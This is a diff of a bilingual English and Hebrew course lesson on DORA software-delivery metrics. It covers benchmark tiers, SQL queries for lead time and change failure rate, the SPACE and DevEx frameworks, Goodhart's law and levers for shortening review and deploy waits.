+    en: `<p>The CTO asks: "are we getting faster?". One team lead shows a chart of pull requests per developer, and it's going up. Another says that customers wait longer than ever for a fix. Both are telling the truth, because they measure different things.</p>
+<p>There is a small set of numbers, tested for more than ten years, that answers the CTO's question. By the end of this lesson you'll be able to compute them from data you already have, find where the time really goes, and stop them from turning into a weapon against people.</p>`,
+    he: `<p>ה-CTO שואל: "אנחנו נעשים מהירים יותר?". ראש צוות אחד מראה גרף של מספר ה-pull requests לכל מפתח, והוא עולה. ראש צוות אחר אומר שלקוחות מחכים לתיקון יותר מאי פעם. שניהם אומרים אמת, כי הם מודדים דברים שונים.</p>
+<p>יש קבוצה קטנה של מספרים, שנבדקת כבר יותר מעשר שנים, שעונה על השאלה של ה-CTO. בסוף השיעור תדע לחשב אותם מנתונים שכבר יש לך, למצוא לאן הזמן הולך באמת, ולמנוע מהם להפוך לנשק נגד אנשים.</p>`
   },
   analogy: {
     en: "A car dashboard shows speed and fuel and engine temperature together. A driver who watches only the speedometer will happily drive at 200 km/h until the engine melts; one who watches only temperature never leaves the parking lot. DORA puts speed (throughput) and engine health (stability) on the same dashboard — and the research finding is that good drivers get both.",
@@ -616,36 +690,40 @@ window.INFRA.lessons.push({
   },
   sections: [
     {
-      h: { en: "The keys: throughput and stability", he: "המדדים: throughput ויציבות" },
+      h: { en: "Five numbers: how fast, and how safely", he: "חמישה מספרים: כמה מהר, וכמה בטוח" },
       body: {
-        en: `<p>DORA (DevOps Research and Assessment, now part of Google Cloud) has surveyed tens of thousands of professionals since 2014 (the book <em>Accelerate</em>, 2018). The core metrics:</p>
+        en: `<p>The numbers come from DORA (DevOps Research and Assessment, now part of Google Cloud). It has surveyed tens of thousands of professionals since 2014, and the early findings were collected in the book <em>Accelerate</em> (2018). In this table, read the question first and the name after it:</p>
 <table>
 <tr><th>Metric</th><th>Question</th><th>Type</th></tr>
 <tr><td><strong>Deployment frequency</strong></td><td>How often do we deploy to production?</td><td>throughput</td></tr>
 <tr><td><strong>Lead time for changes</strong></td><td>Commit → running in production, how long?</td><td>throughput</td></tr>
 <tr><td><strong>Change failure rate</strong></td><td>What % of deployments cause a failure needing remediation (rollback, hotfix, incident)?</td><td>stability</td></tr>
-<tr><td><strong>Failed deployment recovery time</strong></td><td>When a deploy breaks prod, how long to restore? (was "MTTR / time to restore"; renamed in 2023 to exclude non-deploy outages like a cloud region failure)</td><td>stability</td></tr>
+<tr><td><strong>Failed deployment recovery time</strong></td><td>When a deploy breaks prod, how long to restore? (was "MTTR / time to restore"; renamed in 2023 to exclude non-deploy outages like a cloud region failure)</td><td>throughput</td></tr>
 <tr><td><strong>Rework rate</strong> (added 2024)</td><td>What share of deployments are unplanned, done to fix a user-facing bug?</td><td>stability</td></tr>
 </table>
-<p>DORA also tracks <strong>reliability</strong> (meeting your SLOs) as the operational counterpart since 2021: you can deploy perfectly and still run an unreliable service.</p>
-<p>The central finding, repeated every year: throughput and stability are <strong>not</strong> a trade-off. Teams that deploy more often in smaller batches also fail less and recover faster, because small changes are easy to review, test and revert.</p>`,
-        he: `<p>DORA (DevOps Research and Assessment, היום חלק מ-Google Cloud) סוקרים עשרות אלפי אנשי מקצוע מאז 2014 (הספר <em>Accelerate</em>, 2018). המדדים המרכזיים:</p>
+<p>The last column splits them in two. Throughput says how quickly changes move through the system. Stability says how often they go wrong. Recovery time used to be counted as stability, and you'll still see it there in many articles. DORA now groups it with throughput.</p>
+<p>Since 2021 DORA also tracks <strong>reliability</strong>, meaning whether you meet your SLOs. It's a separate question: you can deploy perfectly and still run an unreliable service.</p>
+<p>You would expect a trade: go faster, and break more. The central finding, repeated every year, is that throughput and stability are <strong>not</strong> a trade-off. Teams that deploy more often, in smaller batches, also fail less and recover faster, because a small change is easy to review, test and revert.</p>
+<p>So what is a good number?</p>`,
+        he: `<p>המספרים מגיעים מ-DORA (ר"ת של DevOps Research and Assessment, היום חלק מ-Google Cloud). הם סוקרים עשרות אלפי אנשי מקצוע מאז 2014, והממצאים הראשונים נאספו בספר <em>Accelerate</em> (2018). בטבלה, קרא קודם את השאלה ורק אחריה את השם:</p>
 <table>
 <tr><th>מדד</th><th>השאלה</th><th>סוג</th></tr>
 <tr><td><strong>Deployment frequency</strong></td><td>כמה פעמים אנחנו עושים deploy לפרוד?</td><td>throughput</td></tr>
 <tr><td><strong>Lead time for changes</strong></td><td>מ-commit ועד שזה רץ בפרוד — כמה זמן?</td><td>throughput</td></tr>
 <tr><td><strong>Change failure rate</strong></td><td>כמה אחוז מה-deploys גורמים לתקלה שדורשת תיקון (rollback, hotfix, incident)?</td><td>יציבות</td></tr>
-<tr><td><strong>Failed deployment recovery time</strong></td><td>כש-deploy שובר את פרוד, כמה זמן לוקח לשחזר? (פעם "MTTR / time to restore"; השם שונה ב-2023 כדי להוציא תקלות שלא קשורות ל-deploy, כמו נפילה של region בענן)</td><td>יציבות</td></tr>
+<tr><td><strong>Failed deployment recovery time</strong></td><td>כש-deploy שובר את פרוד, כמה זמן לוקח לשחזר? (פעם "MTTR / time to restore"; השם שונה ב-2023 כדי להוציא תקלות שלא קשורות ל-deploy, כמו נפילה של region בענן)</td><td>throughput</td></tr>
 <tr><td><strong>Rework rate</strong> (נוסף ב-2024)</td><td>איזה חלק מה-deploys הם לא מתוכננים, ונעשים כדי לתקן באג שמשתמשים רואים?</td><td>יציבות</td></tr>
 </table>
-<p>מאז 2021 DORA עוקבים גם אחרי <strong>reliability</strong> (עמידה ב-SLOs) בתור הצד התפעולי: אפשר לעשות deploy מושלם ועדיין להריץ שירות לא אמין.</p>
-<p>הממצא המרכזי, שחוזר כל שנה: throughput ויציבות הם <strong>לא</strong> trade-off. צוותים שעושים deploy יותר פעמים ובמנות קטנות יותר גם נכשלים פחות ומתאוששים מהר יותר, כי שינויים קטנים קל לעבור עליהם, לבדוק ולהחזיר.</p>`
+<p>העמודה האחרונה מחלקת אותם לשניים. throughput אומר כמה מהר שינויים עוברים במערכת. יציבות אומרת כמה פעמים הם משתבשים. פעם ספרו את זמן ההתאוששות כמדד של יציבות, ועדיין תראה אותו שם בהרבה מאמרים. היום DORA משייכים אותו ל-throughput.</p>
+<p>מאז 2021 עוקבים ב-DORA גם אחרי <strong>reliability</strong>, כלומר האם אתה עומד ב-SLOs שלך. זאת שאלה נפרדת: אפשר לעשות deploy מושלם ועדיין להריץ שירות לא אמין.</p>
+<p>היית מצפה לעסקה: מהר יותר, ויותר תקלות. הממצא המרכזי, שחוזר כל שנה, הוא ש-throughput ויציבות הם <strong>לא</strong> trade-off. צוותים שעושים deploy יותר פעמים ובמנות קטנות יותר גם נכשלים פחות ומתאוששים מהר יותר, כי שינוי קטן קל לבדוק, לעבור עליו ולהחזיר.</p>
+<p>אז מהו מספר טוב?</p>`
       }
     },
     {
-      h: { en: "Benchmarks: elite vs low", he: "Benchmarks: elite מול low" },
+      h: { en: "Benchmarks, and how not to use them", he: "Benchmarks, ואיך לא להשתמש בהם" },
       body: {
-        en: `<p>The 2024 State of DevOps report clusters (the medium/high rows famously cross on change failure rate — medium teams failed less but deployed far less):</p>
+        en: `<p>For years DORA grouped the teams it surveyed into four levels. These are the clusters of the 2024 report. Go along the change failure rate row and look for something odd:</p>
 <table>
 <tr><th></th><th>Elite</th><th>High</th><th>Medium</th><th>Low</th></tr>
 <tr><td>Deploy frequency</td><td>on demand (many/day)</td><td>daily – weekly</td><td>weekly – monthly</td><td>monthly – every 6 months</td></tr>
@@ -653,9 +731,11 @@ window.INFRA.lessons.push({
 <tr><td>Change failure rate</td><td>~5%</td><td>~20%</td><td>~10%</td><td>~40%</td></tr>
 <tr><td>Recovery time</td><td>&lt; 1 hour</td><td>&lt; 1 day</td><td>&lt; 1 day</td><td>1 week – 1 month</td></tr>
 </table>
-<p>About 19% of respondents were elite in 2024 and 25% low. The 2025 report (focused on AI-assisted development) moved away from the four-tier ranking toward richer team profiles that also include well-being and friction — a signal that the metrics are a diagnosis tool, not a league table.</p>
-<blockquote>💡 Real world: compare a team with its own past, not with Google. A regulated bank going from quarterly to weekly releases with a 15% → 8% failure rate is a huge win even if it is "medium" on the chart.</blockquote>`,
-        he: `<p>ה-clusters מדוח State of DevOps של 2024 (השורות של medium ו-high מתהפכות ב-change failure rate, וזה מפורסם — צוותי medium נכשלו פחות אבל עשו הרבה פחות deploys):</p>
+<p>The high group fails about twice as often as the medium one (~20% against ~10%). It isn't a typo: medium teams failed less, but deployed far less. Real groups don't line up neatly, and that's a first hint not to treat the table as a ladder.</p>
+<p>About 19% of the respondents were elite in 2024, and 25% were low. The 2025 report, which focused on AI-assisted development, left the four levels for richer team profiles that also include well-being and friction. The metrics are a tool for diagnosis, not a league table.</p>
+<blockquote>💡 Real world: compare a team with its own past, not with Google. A regulated bank that goes from quarterly to weekly releases, while its failure rate drops from 15% to 8%, has won a lot, even if the chart calls it "medium".</blockquote>
+<p>To compare with your past, you need your own numbers.</p>`,
+        he: `<p>במשך שנים חילקו ב-DORA את הצוותים שנסקרו לארבע רמות. אלה הקבוצות מהדוח של 2024. עבור על השורה של change failure rate, וחפש משהו מוזר:</p>
 <table>
 <tr><th></th><th>Elite</th><th>High</th><th>Medium</th><th>Low</th></tr>
 <tr><td>תדירות deploy</td><td>on demand (הרבה ביום)</td><td>יומי – שבועי</td><td>שבועי – חודשי</td><td>חודשי – כל חצי שנה</td></tr>
@@ -663,14 +743,17 @@ window.INFRA.lessons.push({
 <tr><td>Change failure rate</td><td>~5%</td><td>~20%</td><td>~10%</td><td>~40%</td></tr>
 <tr><td>זמן התאוששות</td><td>&lt; שעה</td><td>&lt; יום</td><td>&lt; יום</td><td>שבוע – חודש</td></tr>
 </table>
-<p>בערך 19% מהמשיבים היו elite ב-2024, ו-25% היו low. הדוח של 2025 (שהתמקד בפיתוח בעזרת AI) התרחק מהדירוג בארבע רמות לטובת פרופילים עשירים יותר של צוותים שכוללים גם well-being וחיכוך — סימן לכך שהמדדים הם כלי אבחון, לא טבלת ליגה.</p>
-<blockquote>💡 Real world: תשווה צוות לעבר של עצמו, לא לגוגל. בנק תחת רגולציה שעובר משחרור רבעוני לשבועי, עם ירידה ב-failure rate מ-15% ל-8%, זה ניצחון ענק גם אם בטבלה הוא "medium".</blockquote>`
+<p>קבוצת high נכשלת בערך פי שניים מקבוצת medium (שיעור של ~20% מול ~10%). זאת לא טעות הקלדה: צוותי medium נכשלו פחות, אבל עשו הרבה פחות deploys. קבוצות אמיתיות לא מסתדרות יפה בשורה, וזה רמז ראשון לא לראות בטבלה סולם.</p>
+<p>בערך 19% מהמשיבים היו elite ב-2024, ו-25% היו low. הדוח של 2025, שהתמקד בפיתוח בעזרת AI, עזב את ארבע הרמות לטובת פרופילים עשירים יותר של צוותים, שכוללים גם well-being וחיכוך. המדדים הם כלי אבחון, לא טבלת ליגה.</p>
+<blockquote>💡 מהשטח: השווה צוות לעבר של עצמו, לא לגוגל. בנק תחת רגולציה שעבר משחרור רבעוני לשבועי, וה-failure rate שלו ירד מ-15% ל-8%, ניצח בגדול, גם אם בטבלה הוא "medium".</blockquote>
+<p>כדי להשוות לעבר שלך, אתה צריך את המספרים שלך.</p>`
       }
     },
     {
-      h: { en: "Computing them from real data", he: "לחשב אותם מדאטה אמיתי" },
+      h: { en: "Computing them from data you already have", he: "לחשב אותם מנתונים שכבר יש לך" },
       body: {
-        en: `<p>You need three event streams joined by commit SHA: <strong>changes</strong> (git: commit/PR merge times), <strong>deployments</strong> (CD: which SHA reached prod when, success/failure) and <strong>incidents</strong> (pager/incident tool: start, resolve, linked deploy). Google's open-source Four Keys project did exactly this with webhooks → BigQuery; commercial tools (DX, LinearB, Sleuth, Swarmia, GitLab/GitHub insights) do the same.</p>
+        en: `<p>Three systems already hold the data. Git knows the <strong>changes</strong> (when a commit was made, when a PR was merged). The CD tool knows the <strong>deployments</strong> (which SHA reached prod, when, and whether it succeeded). The pager knows the <strong>incidents</strong> (start, end, and the deploy that caused them). The commit SHA joins them.</p>
+<p>Google's open-source Four Keys project did exactly this, with webhooks into BigQuery. It's archived now, but still a good example to read. Commercial tools (DX, LinearB, Sleuth, Swarmia, and the insights of GitLab and GitHub) do the same. These two queries are the heart of it. In the first, notice that the time is measured per commit, not per deployment:</p>
 <pre>-- Lead time for changes (median, last 30 days)
 -- every commit in a deployment gets lead_time = deployed_at - committed_at
 SELECT APPROX_QUANTILES(TIMESTAMP_DIFF(d.deployed_at, c.committed_at, MINUTE), 100)[OFFSET(50)] AS p50_min,
@@ -685,68 +768,72 @@ WHERE d.env = 'prod' AND d.status = 'success'
 SELECT COUNTIF(caused_failure) / COUNT(*) AS cfr      -- caused_failure: rolled back, hotfixed,
 FROM deployments                                      -- or linked to an incident
 WHERE env = 'prod' AND deployed_at &gt; TIMESTAMP_SUB(CURRENT_TIMESTAMP(), INTERVAL 30 DAY);</pre>
+<p>The first query returns the median and p90 of the lead time, and the second returns the share of deployments that caused a failure. The SQL is the easy part. The mistakes are in the definitions:</p>
 <ul>
-<li><strong>Deployment frequency</strong>: count successful prod deploys per service per day/week; report the median day, not the total across 300 microservices (one chatty service inflates it).</li>
-<li><strong>Lead time</strong>: use medians and p90, not means — one 3-month-old commit dominates an average. Break it into stages: coding (first commit → PR open), pickup (open → first review), review (first review → merge), deploy (merge → prod). The stage breakdown is where the action is.</li>
-<li><strong>Change failure rate</strong>: requires linking a remediation back to the deploy that caused it — tag rollbacks and hotfixes in the pipeline, and add a "caused by deploy" field in your incident template.</li>
-<li><strong>Recovery time</strong>: incident start (detection or first impact) → service restored, for deploy-caused incidents only.</li>
-</ul>`,
-        he: `<p>צריך שלושה זרמי events שמחוברים לפי commit SHA: <strong>changes</strong> (git: זמני commit ו-merge של PR), <strong>deployments</strong> (CD: איזה SHA הגיע לפרוד ומתי, הצלחה או כישלון) ו-<strong>incidents</strong> (כלי ה-pager או ה-incidents: התחלה, סגירה, deploy מקושר). הפרויקט ה-open source של גוגל, Four Keys, עשה בדיוק את זה עם webhooks ל-BigQuery; כלים מסחריים (DX, LinearB, Sleuth, Swarmia, ה-insights של GitLab ו-GitHub) עושים אותו דבר.</p>
-<pre>-- Lead time for changes (median, last 30 days)
--- every commit in a deployment gets lead_time = deployed_at - committed_at
-SELECT APPROX_QUANTILES(TIMESTAMP_DIFF(d.deployed_at, c.committed_at, MINUTE), 100)[OFFSET(50)] AS p50_min,
-       APPROX_QUANTILES(TIMESTAMP_DIFF(d.deployed_at, c.committed_at, MINUTE), 100)[OFFSET(90)] AS p90_min
-FROM deployments d
-JOIN deployment_commits dc ON dc.deploy_id = d.id
-JOIN commits c ON c.sha = dc.sha
-WHERE d.env = 'prod' AND d.status = 'success'
-  AND d.deployed_at &gt; TIMESTAMP_SUB(CURRENT_TIMESTAMP(), INTERVAL 30 DAY);
-
--- Change failure rate
-SELECT COUNTIF(caused_failure) / COUNT(*) AS cfr      -- caused_failure: rolled back, hotfixed,
-FROM deployments                                      -- or linked to an incident
-WHERE env = 'prod' AND deployed_at &gt; TIMESTAMP_SUB(CURRENT_TIMESTAMP(), INTERVAL 30 DAY);</pre>
-<ul>
-<li><strong>Deployment frequency</strong>: סופרים deploys מוצלחים לפרוד לכל שירות ביום או בשבוע; מדווחים את החציון, לא את הסכום על פני 300 microservices (שירות אחד פטפטן מנפח את המספר).</li>
-<li><strong>Lead time</strong>: משתמשים בחציון וב-p90, לא בממוצע — commit אחד בן 3 חודשים משתלט על ממוצע. מפרקים לשלבים: coding (commit ראשון עד פתיחת PR), pickup (פתיחה עד review ראשון), review (review ראשון עד merge), deploy (merge עד פרוד). הפירוק לשלבים הוא המקום שבו נמצאת העבודה האמיתית.</li>
-<li><strong>Change failure rate</strong>: דורש לקשר תיקון בחזרה ל-deploy שגרם לבעיה — מתייגים rollbacks ו-hotfixes ב-pipeline, ומוסיפים שדה "caused by deploy" בתבנית ה-incident.</li>
-<li><strong>Recovery time</strong>: מתחילת ה-incident (זיהוי או השפעה ראשונה) ועד שהשירות חזר, רק ל-incidents שנגרמו מ-deploy.</li>
-</ul>`
-      }
-    },
-    {
-      h: { en: "Beyond DORA: SPACE, DevEx — and Goodhart", he: "מעבר ל-DORA: SPACE, DevEx — ו-Goodhart" },
-      body: {
-        en: `<p>DORA measures the delivery pipeline, not whether engineers are productive or burning out. Two complementary frameworks:</p>
-<ul>
-<li><strong>SPACE</strong> (Forsgren, Storey et al., 2021): <strong>S</strong>atisfaction &amp; well-being, <strong>P</strong>erformance (outcomes), <strong>A</strong>ctivity (counts — PRs, deploys), <strong>C</strong>ommunication &amp; collaboration, <strong>E</strong>fficiency &amp; flow. Rule: pick metrics from at least three dimensions, and mix system data with surveys.</li>
-<li><strong>DevEx</strong> (Noda, Storey, Forsgren, Greiler, 2023): three levers — <strong>feedback loops</strong> (CI time, review latency, deploy time), <strong>cognitive load</strong> (how hard is it to understand and change things), <strong>flow state</strong> (uninterrupted focus time). Measured largely by quarterly developer surveys, cross-checked against telemetry.</li>
+<li><strong>Deployment frequency:</strong> count successful prod deploys per service, and report the median day. A total over 300 microservices is inflated by one chatty service.</li>
+<li><strong>Lead time:</strong> use the median and p90, not the mean, because one 3-month-old commit takes over an average. Then split it into stages: coding (first commit → PR open), pickup (open → first review), review (first review → merge) and deploy (merge → prod).</li>
+<li><strong>Change failure rate:</strong> the fix must be linked to the deploy that caused the problem. Tag rollbacks and hotfixes in the pipeline, and add a "caused by deploy" field to the incident template.</li>
+<li><strong>Recovery time:</strong> from the start of the incident (detection or first impact) until the service is back, only for incidents that a deploy caused.</li>
 </ul>
-<p><strong>Goodhart's law</strong>: "when a measure becomes a target, it ceases to be a good measure". Make deployment frequency a team OKR and you get empty deploys; reward low change failure rate and people stop calling things incidents; count PRs per engineer and PRs get split into confetti. Rules that keep metrics honest:</p>
+<p>The split into stages is the most useful part, and we'll come back to it. But first, what will people do once these numbers are on a screen?</p>`,
+        he: `<p>שלוש מערכות כבר מחזיקות את הנתונים. git יודע מהם ה-<strong>changes</strong> (מתי נעשה commit, מתי PR עבר merge). כלי ה-CD יודע מהם ה-<strong>deployments</strong> (איזה SHA הגיע לפרוד, מתי, והאם הצליח). ה-pager יודע מהם ה-<strong>incidents</strong> (התחלה, סוף, וה-deploy שגרם להם). ה-commit SHA מחבר ביניהם.</p>
+<p>פרויקט ה-open source של גוגל, Four Keys, עשה בדיוק את זה, עם webhooks לתוך BigQuery. הוא כבר ב-archive, אבל עדיין שווה לקרוא אותו כדוגמה. כלים מסחריים (DX, LinearB, Sleuth, Swarmia, וגם ה-insights של GitLab ושל GitHub) עושים אותו דבר. שתי השאילתות האלה הן הלב. בראשונה, שים לב שהזמן נמדד לכל commit ולא לכל deployment:</p>
+<pre>-- Lead time for changes (median, last 30 days)
+-- every commit in a deployment gets lead_time = deployed_at - committed_at
+SELECT APPROX_QUANTILES(TIMESTAMP_DIFF(d.deployed_at, c.committed_at, MINUTE), 100)[OFFSET(50)] AS p50_min,
+       APPROX_QUANTILES(TIMESTAMP_DIFF(d.deployed_at, c.committed_at, MINUTE), 100)[OFFSET(90)] AS p90_min
+FROM deployments d
+JOIN deployment_commits dc ON dc.deploy_id = d.id
+JOIN commits c ON c.sha = dc.sha
+WHERE d.env = 'prod' AND d.status = 'success'
+  AND d.deployed_at &gt; TIMESTAMP_SUB(CURRENT_TIMESTAMP(), INTERVAL 30 DAY);
+
+-- Change failure rate
+SELECT COUNTIF(caused_failure) / COUNT(*) AS cfr      -- caused_failure: rolled back, hotfixed,
+FROM deployments                                      -- or linked to an incident
+WHERE env = 'prod' AND deployed_at &gt; TIMESTAMP_SUB(CURRENT_TIMESTAMP(), INTERVAL 30 DAY);</pre>
+<p>השאילתה הראשונה מחזירה את החציון ואת ה-p90 של ה-lead time, והשנייה את החלק של ה-deployments שגרמו לתקלה. ה-SQL הוא החלק הקל. הטעויות נמצאות בהגדרות:</p>
 <ul>
-<li>Team-level only — never stack-rank individuals on DORA or PR counts.</li>
-<li>Always pair a throughput metric with a stability metric.</li>
+<li><strong>Deployment frequency:</strong> סופרים deploys מוצלחים לפרוד לכל שירות, ומדווחים את היום החציוני. סכום על פני 300 microservices מתנפח בגלל שירות אחד פטפטן.</li>
+<li><strong>Lead time:</strong> משתמשים בחציון וב-p90, לא בממוצע, כי commit אחד בן 3 חודשים משתלט על ממוצע. אחר כך מפרקים לשלבים: coding (מה-commit הראשון עד פתיחת ה-PR), pickup (מהפתיחה עד ה-review הראשון), review (משם עד ה-merge) ו-deploy (מה-merge עד פרוד).</li>
+<li><strong>Change failure rate:</strong> צריך לקשר את התיקון ל-deploy שגרם לבעיה. מתייגים rollbacks ו-hotfixes ב-pipeline, ומוסיפים שדה "caused by deploy" לתבנית ה-incident.</li>
+<li><strong>Recovery time:</strong> מתחילת ה-incident (זיהוי או השפעה ראשונה) ועד שהשירות חזר, רק ל-incidents שנגרמו מ-deploy.</li>
+</ul>
+<p>הפירוק לשלבים הוא החלק הכי שימושי, ועוד נחזור אליו. אבל קודם, מה אנשים יעשו כשהמספרים האלה יופיעו על מסך?</p>`
+      }
+    },
+    {
+      h: { en: "What DORA can't see, and what targets do to people", he: "מה DORA לא רואה, ומה יעדים עושים לאנשים" },
+      body: {
+        en: `<p>DORA measures the pipeline. It doesn't know if the engineers are productive, or close to burning out. Two frameworks complete the picture.</p>
+<p><strong>SPACE</strong> (Forsgren, Storey et al., 2021) has five dimensions: <strong>S</strong>atisfaction and well-being, <strong>P</strong>erformance (outcomes), <strong>A</strong>ctivity (counts of PRs and deploys), <strong>C</strong>ommunication and collaboration, and <strong>E</strong>fficiency and flow. Choose metrics from at least three of them, and mix data from systems with surveys.</p>
+<p><strong>DevEx</strong> (Noda, Storey, Forsgren, Greiler, 2023) asks what slows a developer down: <strong>feedback loops</strong> (CI time, review latency, deploy time), <strong>cognitive load</strong> (how hard it is to understand and change things) and <strong>flow state</strong> (time to focus without interruptions). It's measured mostly by quarterly surveys, checked against telemetry.</p>
+<p>Any of these numbers can be ruined by one decision: making it a target. <strong>Goodhart's law</strong> says that "when a measure becomes a target, it ceases to be a good measure". Make deployment frequency a team OKR, and you get empty deploys. Reward a low change failure rate, and people stop calling things incidents. Count PRs per engineer, and PRs get cut into confetti. Three rules keep the numbers honest:</p>
+<ul>
+<li>Team level only. Never rank people by DORA or by PR counts.</li>
+<li>Always show a throughput metric next to a stability metric.</li>
 <li>Use them to ask "where is the bottleneck?", and let the team that owns the system own the dashboard.</li>
 </ul>
-<blockquote>⚠️ Production tip: AI coding assistants raise activity metrics (more code, more PRs) quickly. The 2024 and 2025 DORA reports found that higher AI adoption could coincide with lower delivery stability when batch sizes grew — watch PR size and change failure rate, not lines of code.</blockquote>`,
-        he: `<p>DORA מודד את ה-pipeline של ה-delivery, לא אם המהנדסים פרודוקטיביים או נשחקים. שתי מסגרות משלימות:</p>
+<blockquote>⚠️ Production tip: AI coding assistants quickly raise activity (more code, more PRs). The 2024 and 2025 DORA reports found that higher AI adoption can come with lower delivery stability when batches grow. Watch PR size and change failure rate, not lines of code.</blockquote>
+<p>So let's ask that question, where is the bottleneck, about a real-looking team.</p>`,
+        he: `<p>DORA מודד את ה-pipeline. הוא לא יודע אם המהנדסים פרודוקטיביים, או קרובים לשחיקה. שתי מסגרות משלימות את התמונה.</p>
+<p>ל-<strong>SPACE</strong> (Forsgren, Storey ואחרים, 2021) יש חמישה ממדים: Satisfaction (שביעות רצון ו-well-being), Performance (תוצאות), Activity (ספירות של PR-ים ו-deploys), Communication (תקשורת ושיתוף פעולה) ו-Efficiency (יעילות ו-flow). בוחרים מדדים מלפחות שלושה מהם, ומשלבים נתונים מהמערכות עם סקרים.</p>
+<p><strong>DevEx</strong> (Noda, Storey, Forsgren, Greiler, 2023) שואל מה מאט מפתח: <strong>feedback loops</strong> (זמן CI, המתנה ל-review, זמן deploy), <strong>cognitive load</strong> (כמה קשה להבין ולשנות דברים) ו-<strong>flow state</strong> (זמן ריכוז בלי הפרעות). מודדים אותו בעיקר בסקרים רבעוניים, ומצליבים עם טלמטריה.</p>
+<p>החלטה אחת יכולה לקלקל כל אחד מהמספרים האלה: להפוך אותו ליעד. <strong>Goodhart's law</strong> אומר ש"כשמדד הופך ליעד, הוא מפסיק להיות מדד טוב". הפוך את תדירות ה-deploy ל-OKR של הצוות, ותקבל deploys ריקים. תגמל change failure rate נמוך, ואנשים יפסיקו לקרוא לדברים incidents. ספור PR-ים לכל מהנדס, וה-PR-ים יתפרקו לקונפטי. שלושה כללים שומרים על המספרים כנים:</p>
 <ul>
-<li><strong>SPACE</strong> (Forsgren, Storey ואחרים, 2021): <strong>S</strong>atisfaction &amp; well-being, <strong>P</strong>erformance (תוצאות), <strong>A</strong>ctivity (ספירות — PR-ים, deploys), <strong>C</strong>ommunication &amp; collaboration, <strong>E</strong>fficiency &amp; flow. הכלל: לבחור מדדים מלפחות שלושה ממדים, ולשלב דאטה מהמערכות עם סקרים.</li>
-<li><strong>DevEx</strong> (Noda, Storey, Forsgren, Greiler, 2023): שלושה מנופים — <strong>feedback loops</strong> (זמן CI, זמן המתנה ל-review, זמן deploy), <strong>cognitive load</strong> (כמה קשה להבין ולשנות דברים), <strong>flow state</strong> (זמן ריכוז בלי הפרעות). נמדד בעיקר בסקרי מפתחים רבעוניים, שמוצלבים עם טלמטריה.</li>
+<li>רק ברמת הצוות. אף פעם לא מדרגים אנשים לפי DORA או לפי מספר PR-ים.</li>
+<li>תמיד מציגים מדד throughput ליד מדד יציבות.</li>
+<li>משתמשים בהם כדי לשאול "איפה צוואר הבקבוק?", ונותנים לצוות שמחזיק את המערכת להחזיק גם את ה-dashboard.</li>
 </ul>
-<p><strong>Goodhart's law</strong>: "כשמדד הופך ליעד, הוא מפסיק להיות מדד טוב". תהפוך את תדירות ה-deploy ל-OKR של הצוות ותקבל deploys ריקים; תתגמל change failure rate נמוך ואנשים יפסיקו לקרוא לדברים incidents; תספור PR-ים לכל מהנדס וה-PR-ים יתפרקו לקונפטי. כללים ששומרים על המדדים כנים:</p>
-<ul>
-<li>רק ברמת הצוות — אף פעם לא לדרג אנשים לפי DORA או מספר PR-ים.</li>
-<li>תמיד לזווג מדד throughput עם מדד יציבות.</li>
-<li>להשתמש בהם כדי לשאול "איפה צוואר הבקבוק?", ולתת לצוות שמחזיק את המערכת להחזיק גם את ה-dashboard.</li>
-</ul>
-<blockquote>⚠️ Production tip: עוזרי קוד מבוססי AI מעלים מהר את מדדי ה-activity (יותר קוד, יותר PR-ים). הדוחות של DORA מ-2024 ו-2025 מצאו שאימוץ AI גבוה יכול ללכת יחד עם יציבות delivery נמוכה יותר כשגודל המנות גדל — תסתכל על גודל PR ועל change failure rate, לא על שורות קוד.</blockquote>`
+<blockquote>⚠️ טיפ לפרודקשן: עוזרי קוד מבוססי AI מעלים מהר את ה-activity (יותר קוד, יותר PR-ים). הדוחות של DORA מ-2024 ומ-2025 מצאו שאימוץ AI גבוה יכול לבוא יחד עם יציבות delivery נמוכה יותר כשהמנות גדלות. הסתכל על גודל ה-PR ועל change failure rate, לא על שורות קוד.</blockquote>
+<p>אז בוא נשאל את השאלה הזאת, איפה צוואר הבקבוק, על צוות לדוגמה.</p>`
       }
     },
     {
-      h: { en: "Levers that actually cut lead time", he: "המנופים שבאמת מקצרים lead time" },
+      h: { en: "The biggest box is waiting", he: "הקופסה הכי גדולה היא המתנה" },
       body: {
-        en: `<p>A typical breakdown for a team with a 4-day median lead time: coding 1.2 days, <strong>waiting for first review 1.6 days</strong>, review 0.4 days, merge → prod 0.8 days (nightly deploy + manual approval). The biggest box is usually waiting, not working.</p>
+        en: `<p>Take a team with a median lead time of 4 days, and split it: coding 1.2 days, <strong>waiting for the first review 1.6 days</strong>, review 0.4 days, merge → prod 0.8 days (a nightly deploy and a manual approval). Faster typing wouldn't help much. The biggest box is usually waiting, not working.</p>
+<p>Each kind of waiting has its own lever. Find the row that sounds like your team:</p>
 <table>
 <tr><th>Bottleneck</th><th>Lever</th><th>Typical effect</th></tr>
 <tr><td>Big PRs</td><td>PR size norm (≈ &lt;400 changed lines), stacked diffs, feature flags</td><td>review time drops sharply; review quality rises</td></tr>
@@ -756,8 +843,11 @@ WHERE env = 'prod' AND deployed_at &gt; TIMESTAMP_SUB(CURRENT_TIMESTAMP(), INTER
 <tr><td>Batched deploys</td><td>deploy on every merge, merge queue, automated canary instead of manual approval</td><td>merge → prod from a day to under an hour</td></tr>
 <tr><td>Change approval board</td><td>replace with peer review + automated policy checks (DORA found heavyweight CABs correlate with worse performance)</td><td>removes multi-day waits</td></tr>
 </table>
-<blockquote>💡 Real world: start by measuring one thing for two weeks — PR open → merge time by stage. Most teams discover a single dominant wait state, fix it in a month, and only then need a full metrics platform.</blockquote>`,
-        he: `<p>פירוק טיפוסי לצוות עם lead time חציוני של 4 ימים: coding 1.2 ימים, <strong>המתנה ל-review ראשון 1.6 ימים</strong>, review 0.4 ימים, מ-merge לפרוד 0.8 ימים (deploy לילי + אישור ידני). הקופסה הכי גדולה היא בדרך כלל המתנה, לא עבודה.</p>
+<p>Most of these levers are agreements between people, and not new tools. The first row also helps the others, because small PRs are picked up sooner and fail less.</p>
+<blockquote>💡 Real world: start by measuring one thing for two weeks, the time from PR open to merge, by stage. Most teams discover one dominant wait, fix it within a month, and only then need a full metrics platform.</blockquote>
+<p>Now you can answer the CTO. PRs per developer show activity. "Are we getting faster?" is answered by the lead time of the team against its own past, next to its change failure rate. To shorten the review stage, read <a href="#/lesson/pr-code-review-quality">Code Review and Quality Gates</a>. To shorten the way to prod, read <a href="#/lesson/release-engineering">Release Engineering</a>.</p>`,
